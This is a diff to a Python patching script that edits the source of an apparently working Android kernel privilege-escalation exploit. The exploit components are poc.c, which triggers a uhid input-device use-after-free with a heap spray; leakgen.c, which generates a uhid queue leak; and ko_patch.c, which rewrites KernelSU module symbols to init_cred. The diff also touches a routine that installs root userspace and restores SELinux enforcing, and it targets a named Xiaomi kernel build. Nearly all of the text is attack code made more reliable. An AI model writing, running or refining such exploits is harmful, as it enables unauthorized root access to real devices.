+        if (restore_enforcing("already-live") != 0)
+            return -1;
+    }
+    printf("[ksu] module live\n");
+    fails = ksu_install_userspace();
+    if (restore_enforcing("userspace") != 0)
+        return -1;
+    printf("[ksu] userspace failures=%d module=%d enforce=%d\n", fails,
+           module_live(), read_int_file("/sys/fs/selinux/enforce"));
+    return fails == 0 ? 0 : -1;
+}
+'''
+    k = k[:_s] + _new
+
     open(kp, "w").write(k)
 
-    # vuln_precheck: add the diting release.
-    pv = os.path.join(DST, "vuln_precheck.h")
-    v = open(pv).read()
-    old = '    "5.15.178-android13-8-00021-g6f2f96be86b9-ab13729987",\n'
-    if v.count(old) != 1:
-        die("vuln_precheck known[] entry not found")
-    v = v.replace(old, old +
-                  '    /* diting 5.10.246 vendor build (Redmi K50 Ultra). */\n'
-                  '    "5.10.246-android12-9-00021-gc9ff65e4f0d7-ab15866348",\n')
-    open(pv, "w").write(v)
+    # --- poc.c: same-CPU spray distribution, validation, error checks ---
+    pp = os.path.join(DST, "poc.c")
+    p = open(pp).read()
+
+    _old = """\tif (cpu >= 0) {
+\t\tCPU_ZERO(&set);
+\t\tCPU_SET(cpu, &set);
+\t\tif (sched_setaffinity(0, sizeof(set), &set) < 0) {
+\t\t\tperror("sched_setaffinity");
+\t\t\treturn -1;
+\t\t}
+\t}"""
+    _new = """\tif (cpu < -1 || cpu >= CPU_SETSIZE) {
+\t\tfprintf(stderr, "invalid cpu %d\\n", cpu);
+\t\treturn -1;
+\t}
+\tif (cpu >= 0) {
+\t\tCPU_ZERO(&set);
+\t\tCPU_SET(cpu, &set);
+\t\tif (sched_setaffinity(0, sizeof(set), &set) < 0) {
+\t\t\tperror("sched_setaffinity");
+\t\t\treturn -1;
+\t\t}
+\t}"""
+    if p.count(_old) != 1:
+        die("poc spray_setup cpu block not found")
+    p = p.replace(_old, _new)
+
+    _old = """static int spray_fire(int n, const unsigned char *buf, int payload_mode) {
+\tcpu_set_t saved, one;
+\tlong per_cpu;
+
+\tbuild_payload((unsigned char *)buf, SPRAY_LEN, payload_mode);
+
+\tif (sched_getaffinity(0, sizeof(saved), &saved) < 0)
+\t\treturn -1;
+\tif (n >= 8) {
+\t\tper_cpu = n / 8;
+\t\tfor (int c = 0; c < 8; c++) {
+\t\t\tif (!CPU_ISSET(c, &saved))
+\t\t\t\tcontinue;
+\t\t\tCPU_ZERO(&one);
+\t\t\tCPU_SET(c, &one);
+\t\t\tsched_setaffinity(0, sizeof(one), &one);
+\t\t\tfor (long i = 0; i < per_cpu; i++) {
+\t\t\t\tint p = (int)(i % SPRAY_PAIRS);
+\t\t\t\tif (write(spray_fd[p][0], buf, SPRAY_LEN) !=
+\t\t\t\t    (ssize_t)SPRAY_LEN) {
+\t\t\t\t\tperror("spray write");
+\t\t\t\t\treturn -1;
+\t\t\t\t}
+\t\t\t}
+\t\t}
+\t\tsched_setaffinity(0, sizeof(saved), &saved);
+\t} else {
+\t\tfor (long i = 0; i < n; i++) {
+\t\t\tint p = (int)(i % SPRAY_PAIRS);
+\t\t\tif (write(spray_fd[p][0], buf, SPRAY_LEN) !=
+\t\t\t    (ssize_t)SPRAY_LEN) {
+\t\t\t\tperror("spray write");
+\t\t\t\treturn -1;
+\t\t\t}
+\t\t}
+\t}
+\treturn 0;
+}"""
+    _new = """static int spray_fire(int n, const unsigned char *buf, int payload_mode) {
+\tcpu_set_t saved, one;
+\tint avail = 0, idx = 0;
+\tlong per_cpu, extra;
+
+\tbuild_payload((unsigned char *)buf, SPRAY_LEN, payload_mode);
+
+\tif (n <= 0)
+\t\treturn 0;
+\tif (sched_getaffinity(0, sizeof(saved), &saved) < 0)
+\t\treturn -1;
+\tfor (int c = 0; c < CPU_SETSIZE; c++)
+\t\tif (CPU_ISSET(c, &saved))
+\t\t\tavail++;
+\tif (avail <= 0)
+\t\treturn -1;
+\tper_cpu = n / avail;
+\textra = n % avail;
+\tfor (int c = 0; c < CPU_SETSIZE; c++) {
+\t\tlong count;
+
+\t\tif (!CPU_ISSET(c, &saved))
+\t\t\tcontinue;
+\t\tcount = per_cpu + (idx++ < extra ? 1 : 0);
+\t\tCPU_ZERO(&one);
+\t\tCPU_SET(c, &one);
+\t\tif (sched_setaffinity(0, sizeof(one), &one) < 0) {
+\t\t\tperror("sched_setaffinity");
+\t\t\tsched_setaffinity(0, sizeof(saved), &saved);
+\t\t\treturn -1;
+\t\t}
+\t\tfor (long i = 0; i < count; i++) {
+\t\t\tint sp = (int)(i % SPRAY_PAIRS);
+\t\t\tif (write(spray_fd[sp][0], buf, SPRAY_LEN) !=
+\t\t\t    (ssize_t)SPRAY_LEN) {
+\t\t\t\tperror("spray write");
+\t\t\t\tsched_setaffinity(0, sizeof(saved), &saved);
+\t\t\t\treturn -1;
+\t\t\t}
+\t\t}
+\t}
+\tsched_setaffinity(0, sizeof(saved), &saved);
+\treturn 0;
+}"""
+    if p.count(_old) != 1:
+        die("poc spray_fire block not found")
+    p = p.replace(_old, _new)
+
+    # poc: reject bad --cpu values.
+    _old = """\t\t} else if (!strcmp(argv[i], "--cpu") && i + 1 < argc) {
+\t\t\tcpu = atoi(argv[++i]);"""
+    _new = """\t\t} else if (!strcmp(argv[i], "--cpu") && i + 1 < argc) {
+\t\t\tchar *end = NULL;
+\t\t\tlong v;
+\t\t\terrno = 0;
+\t\t\tv = strtol(argv[++i], &end, 10);
+\t\t\tif (errno || !end || *end || v < -1 || v >= CPU_SETSIZE) {
+\t\t\t\tfprintf(stderr, "invalid --cpu value\\n");
+\t\t\t\treturn 2;
+\t\t\t}
+\t\t\tcpu = (int)v;"""
+    if p.count(_old) != 1:
+        die("poc cpu option block not found")
+    p = p.replace(_old, _new)
+
+    # poc: close fds on all early exits and check pump/spray results.
+    _old = """\tif (spray_n > 0 && spray_setup(cpu, &spray_buf) < 0)
+\t\treturn 1;
+
+\tint fd_t = uhid_open();
+\tif (fd_t < 0)
+\t\treturn 1;
+\tint fd_p = uhid_open();
+\tif (fd_p < 0)
+\t\treturn 1;
+
+\tlong t0 = now_ms();
+\tif (uhid_create(fd_t, NAME_TOUCH, PHYS_COMMON, 0x1101,
+\t\t\trdesc_touch, sizeof(rdesc_touch)) < 0)
+\t\treturn 1;
+\tif (uhid_create(fd_p, NAME_PAD, PHYS_COMMON, 0x1102,
+\t\t\trdesc_pad, sizeof(rdesc_pad)) < 0)
+\t\treturn 1;
+\tprintf("[*] created touch(pid=0x1101) + pad(pid=0x1102), same phys\\n");
+
+\tif (!probe_only) {
+\t\tpump_until_start(fd_t, t0 + 1000);
+\t\tpump_until_start(fd_p, t0 + 1000);
+\t\tprintf("[*] both devices probed\\n");
+\t}"""
+    _new = """\tif (spray_n > 0 && spray_setup(cpu, &spray_buf) < 0)
+\t\treturn 1;
+
+\tint rc = 1;
+\tint fd_t = -1, fd_p = -1;
+\tint touch_created = 0, pad_created = 0;
+\tlong t0 = now_ms();
+\tfd_t = uhid_open();
+\tif (fd_t < 0)
+\t\tgoto out;
+\tfd_p = uhid_open();
+\tif (fd_p < 0)
+\t\tgoto out;
+\tif (uhid_create(fd_t, NAME_TOUCH, PHYS_COMMON, 0x1101,
+\t\t\trdesc_touch, sizeof(rdesc_touch)) < 0)
+\t\tgoto out;
+\ttouch_created = 1;
+\tif (uhid_create(fd_p, NAME_PAD, PHYS_COMMON, 0x1102,
+\t\t\trdesc_pad, sizeof(rdesc_pad)) < 0)
+\t\tgoto out;
+\tpad_created = 1;
+\tprintf("[*] created touch(pid=0x1101) + pad(pid=0x1102), same phys\\n");
+
+\tif (!probe_only) {
+\t\tint p1 = pump_until_start(fd_t, t0 + 1000);
+\t\tint p2 = pump_until_start(fd_p, t0 + 1000);
+\t\tif (p1 < 0 || p2 < 0) {
+\t\t\tfprintf(stderr, "[-] probe pump failed\\n");
+\t\t\tgoto out;
+\t\t}
+\t\tif (!p1 || !p2)
+\t\t\tfprintf(stderr, "[!] probe START not seen before timeout\\n");
+\t\tprintf("[*] both devices probed\\n");
+\t}"""
+    if p.count(_old) != 1:
+        die("poc main setup block not found")
+    p = p.replace(_old, _new)
+
+    _old = """\tif (destroy_only || probe_only) {
+\t\tprintf("[*] probe/destroy-only mode: nothing triggered\\n");
+\t\tuhid_destroy(fd_t);
+\t\tuhid_destroy(fd_p);
+\t\treturn 0;
+\t}"""
+    _new = """\tif (destroy_only || probe_only) {
+\t\tprintf("[*] probe/destroy-only mode: nothing triggered\\n");
+\t\trc = 0;
+\t\tgoto out;
+\t}"""
+    if p.count(_old) != 1:
+        die("poc probe_only block not found")
+    p = p.replace(_old, _new)
+
+    _old = """\tprintf("[*] destroying touch side (frees its input_dev)\\n");
+\tuhid_destroy(fd_t);"""
+    _new = """\tprintf("[*] destroying touch side (frees its input_dev)\\n");
+\tuhid_destroy(fd_t);
+\ttouch_created = 0;"""
+    if p.count(_old) != 1:
+        die("poc destroy touch block not found")
+    p = p.replace(_old, _new)
+
+    _old = """\t\tif (spread_ms > 0) {
+\t\t\tprintf("[*] spreading %ld skbs over %ldms (payload=%d)\\n",
+\t\t\t\tspray_n, spread_ms, payload_mode);
+\t\t\tspray_spread(spray_n, spread_ms, spray_buf,
+\t\t\t\t     payload_mode);
+\t\t} else {
+\t\t\tprintf("[*] spraying %ld x %luB skbs (payload=%d)\\n",
+\t\t\t\tspray_n, SPRAY_LEN, payload_mode);
+\t\t\tspray_fire(spray_n, spray_buf, payload_mode);
+\t\t}"""
+    _new = """\t\tif (spread_ms > 0) {
+\t\t\tprintf("[*] spreading %ld skbs over %ldms (payload=%d)\\n",
+\t\t\t\tspray_n, spread_ms, payload_mode);
+\t\t\tif (spray_spread(spray_n, spread_ms, spray_buf,
+\t\t\t\t\t payload_mode) < 0) {
+\t\t\t\tfprintf(stderr, "[-] spray failed\\n");
+\t\t\t\tgoto out;
+\t\t\t}
+\t\t} else {
+\t\t\tprintf("[*] spraying %ld x %luB skbs (payload=%d)\\n",
+\t\t\t\tspray_n, SPRAY_LEN, payload_mode);
+\t\t\tif (spray_fire(spray_n, spray_buf, payload_mode) < 0) {
+\t\t\t\tfprintf(stderr, "[-] spray failed\\n");
+\t\t\t\tgoto out;
+\t\t\t}
+\t\t}"""
+    if p.count(_old) != 1:
+        die("poc spray dispatch block not found")
+    p = p.replace(_old, _new)
+
+    _old = """\tlong dl = now_ms() + 300;
+\tpump_until_start(fd_p, dl); /* drain events briefly */
+
+\tuhid_destroy(fd_p);
+\tspray_release();
+\tprintf("[+] sequence complete\\n");
+\treturn 0;
+}"""
+    _new = """\tlong dl = now_ms() + 300;
+\tint pr = pump_until_start(fd_p, dl); /* drain events briefly */
+\tif (pr < 0)
+\t\tfprintf(stderr, "[!] final pump failed\\n");
+
+\tuhid_destroy(fd_p);
+\tpad_created = 0;
+\tprintf("[+] sequence complete\\n");
+\trc = 0;
+out:
+\tif (pad_created)
+\t\tuhid_destroy(fd_p);
+\tif (touch_created)
+\t\tuhid_destroy(fd_t);
+\tif (fd_p >= 0)
+\t\tclose(fd_p);
+\tif (fd_t >= 0)
+\t\tclose(fd_t);
+\tspray_release();
+\treturn rc;
+}"""
+    if p.count(_old) != 1:
+        die("poc tail block not found")
+    p = p.replace(_old, _new)
+    open(pp, "w").write(p)
+
+    # --- leakgen.c: check read/write errors and errno handling -----------
+    lp = os.path.join(DST, "leakgen.c")
+    l = open(lp).read()
+
+    _old = "#include <linux/uhid.h>\n"
+    _new = "#include <linux/uhid.h>\n#include <poll.h>\n"
+    if l.count(_old) != 1:
+        die("leakgen include block not found")
+    l = l.replace(_old, _new)
+
+    _old = """    if (noread) {
+        /* Reply without reading: report ids are a simple incrementing counter,
+         * so ids 1..16 cover the probe request.  Queued events stay in outq[]
+         * until a read() consumes them. */
+        for (int round = 0; round < 8; round++) {
+            for (unsigned id = 1; id <= 16; id++) {
+                memset(&w, 0, sizeof(w));
+                w.type = UHID_GET_REPORT_REPLY;
+                w.u.get_report_reply.id = id;
+                write(fd, &w, sizeof(w));
+            }
+            usleep(20000);
+        }
+        printf("blind replies sent (queue kept resident)\\n");
+        started = 1;
+        ready = 1;
+        t_ready = now_ms();
+    }
+
+    while (now_ms() - t0 < hold) {
+        int rn = noread ? -1 : read(fd, &r, sizeof(r));
+        if (rn > 0) {
+            drained = 0;
+            if (r.type == UHID_START) {
+                started = 1;
+                printf("START at +%lldms\\n", now_ms() - t0);
+            } else if (r.type == UHID_GET_REPORT) {
+                memset(&w, 0, sizeof(w));
+                w.type = UHID_GET_REPORT_REPLY;
+                w.u.get_report_reply.id = r.u.get_report.id;
+                write(fd, &w, sizeof(w));
+            } else if (r.type == UHID_SET_REPORT) {
+                memset(&w, 0, sizeof(w));
+                w.type = UHID_SET_REPORT_REPLY;
+                w.u.set_report_reply.id = r.u.set_report.id;
+                write(fd, &w, sizeof(w));
+            }
+        } else if (!noread) {
+            if (started) drained++;
+            if (drained >= 2 && !ready) {
+                ready = 1;
+                t_ready = now_ms();
+                printf("queue drained at +%lldms\\n", t_ready - t0);
+            }
+        }
+        if (ready && sent < 6) {
+            /* Delay the first report so a launcher can open evread first. */
+            if (now_ms() - t_ready < 1500 + sent * 200) { usleep(20000); continue; }
+            if (send_input2(fd) == 0) sent++;
+        }
+        usleep(20000);
+    }
+    memset(&w, 0, sizeof(w));
+    w.type = UHID_DESTROY;
+    write(fd, &w, sizeof(w));
+    close(fd);
+    printf("DONE\\n");
+    return 0;
+}"""
+    _new = """    int fail = 0;
+
+    if (noread) {
+        /* Reply without reading: report ids are a simple incrementing counter,
+         * so ids 1..16 cover the probe request.  Queued events stay in outq[]
+         * until a read() consumes them. */
+        for (int round = 0; round < 8 && !fail; round++) {
+            for (unsigned id = 1; id <= 16; id++) {
+                memset(&w, 0, sizeof(w));
+                w.type = UHID_GET_REPORT_REPLY;
+                w.u.get_report_reply.id = id;
+                if (write(fd, &w, sizeof(w)) != sizeof(w)) {
+                    perror("write blind reply");
+                    fail = 1;
+                    break;
+                }
+            }
+            usleep(20000);
+        }
+        if (!fail) {
+            printf("blind replies sent (queue kept resident)\\n");
+            started = 1;
+            ready = 1;
+            t_ready = now_ms();
+        }
+    }
+
+    while (!fail && now_ms() - t0 < hold) {
+        if (!noread) {
+            struct pollfd pfd;
+            int pr;
+
+            pfd.fd = fd;
+            pfd.events = POLLIN;
+            pfd.revents = 0;
+            pr = poll(&pfd, 1, 20);
+            if (pr < 0) {
+                if (errno != EINTR) {
+                    perror("poll uhid");
+                    fail = 1;
+                    break;
+                }
+            } else if (pr == 0) {
+                /* Empty poll window after START: queue is drained. */
+                if (started) drained++;
+                if (drained >= 2 && !ready) {
+                    ready = 1;
+                    t_ready = now_ms();
+                    printf("queue drained at +%lldms\\n", t_ready - t0);
+                }
+            } else if (pfd.revents & (POLLERR | POLLHUP | POLLNVAL)) {
+                fprintf(stderr, "uhid poll error revents=%#x\\n",
+                        pfd.revents);
+                fail = 1;
+                break;
+            } else if (pfd.revents & POLLIN) {
+                int rn = read(fd, &r, sizeof(r));
+
+                if (rn > 0) {
+                    drained = 0;
+                    if (r.type == UHID_START) {
+                        started = 1;
+                        printf("START at +%lldms\\n", now_ms() - t0);
+                    } else if (r.type == UHID_GET_REPORT) {
+                        memset(&w, 0, sizeof(w));
+                        w.type = UHID_GET_REPORT_REPLY;
+                        w.u.get_report_reply.id = r.u.get_report.id;
+                        if (write(fd, &w, sizeof(w)) != sizeof(w)) {
+                            perror("write get_report_reply");
+                            fail = 1;
+                            break;
+                        }
+                    } else if (r.type == UHID_SET_REPORT) {
+                        memset(&w, 0, sizeof(w));
+                        w.type = UHID_SET_REPORT_REPLY;
+                        w.u.set_report_reply.id = r.u.set_report.id;
+                        if (write(fd, &w, sizeof(w)) != sizeof(w)) {
+                            perror("write set_report_reply");
+                            fail = 1;
+                            break;
+                        }
+                    }
+                } else if (rn < 0 && errno == EINTR) {
+                    /* retry */
+                } else if (rn == 0) {
+                    fprintf(stderr, "uhid read EOF\\n");
+                    fail = 1;
+                    break;
+                } else if (errno == EAGAIN || errno == EWOULDBLOCK) {
+                    /* Spurious readiness; EAGAIN is not queue-drained. */
+                } else {
+                    perror("read uhid");
+                    fail = 1;
+                    break;
+                }
+            }
+        }
+        if (ready && sent < 6) {
+            /* Delay the first report so a launcher can open evread first. */
+            if (now_ms() - t_ready < 1500 + sent * 200) { usleep(20000); continue; }
+            if (send_input2(fd) == 0) sent++;
+        }
+        usleep(20000);
+    }
+    memset(&w, 0, sizeof(w));
+    w.type = UHID_DESTROY;
+    if (write(fd, &w, sizeof(w)) != sizeof(w)) {
+        perror("write destroy");
+        fail = 1;
+    }
+    close(fd);
+    printf("DONE\\n");
+    return fail ? 1 : 0;
+}"""
+    if l.count(_old) != 1:
+        die("leakgen main loop block not found")
+    l = l.replace(_old, _new)
+    open(lp, "w").write(l)
+
+    # --- ko_patch.c: validate init_cred and track_throne symbols --------
+    kp2 = os.path.join(DST, "ko_patch.c")
+    kp_src = open(kp2).read()
+    _old = "#define SHN_ABS 0xFFF1\n"
+    _new = ("#define SHN_UNDEF 0\n"
+            "#define SHN_LORESERVE 0xFF00\n"
+            "#define SHN_ABS 0xFFF1\n"
+            "#define STB_GLOBAL 1\n"
+            "#define STB_WEAK 2\n"
+            "#define STT_NOTYPE 0\n"
+            "#define STT_OBJECT 1\n"
+            "#define STT_FUNC 2\n")
+    if kp_src.count(_old) != 1:
+        die("ko_patch SHN_ABS define not found")
+    kp_src = kp_src.replace(_old, _new)
+
+    _old = """        if (!sn)
+            continue;
+        if (!strcmp(sn, "track_throne")) {
+            track_idx = (int)i;
+            track_val = rd64(e + 8);
+            track_size = rd64(e + 16);
+        } else if (!strcmp(sn, "ksu_cred")) {
+            ksu_idx = (int)i;
+        } else if (!strcmp(sn, "init_cred")) {
+            already = 1;
+        }"""
+    _new = """        if (!sn)
+            continue;
+        {
+            unsigned char info = e[4];
+            unsigned char type = info & 0xfu;
+            unsigned char bind = info >> 4;
+            uint16_t shndx = rd16(e + 6);
+
+            if (!strcmp(sn, "track_throne")) {
+                if (shndx == (uint16_t)text_i && type == STT_FUNC &&
+                    (bind == STB_GLOBAL || bind == STB_WEAK)) {
+                    track_idx = (int)i;
+                    track_val = rd64(e + 8);
+                    track_size = rd64(e + 16);
+                }
+            } else if (!strcmp(sn, "ksu_cred")) {
+                if (shndx == SHN_UNDEF)
+                    ksu_idx = (int)i;
+            } else if (!strcmp(sn, "init_cred")) {
+                /* Only a defined, externally-visible data symbol is a
+                 * usable replacement target; an unresolved init_cred
+                 * entry must not skip the track_throne rewrite. */
+                if (shndx != SHN_UNDEF && shndx < SHN_LORESERVE &&
+                    (type == STT_OBJECT || type == STT_NOTYPE) &&
+                    (bind == STB_GLOBAL || bind == STB_WEAK))
+                    already = 1;
+            }
+        }"""
+    if kp_src.count(_old) != 1:
+        die("ko_patch symbol loop block not found")
+    kp_src = kp_src.replace(_old, _new)
+    open(kp2, "w").write(kp_src)
 
     print("[+] patched source written to", DST)
 
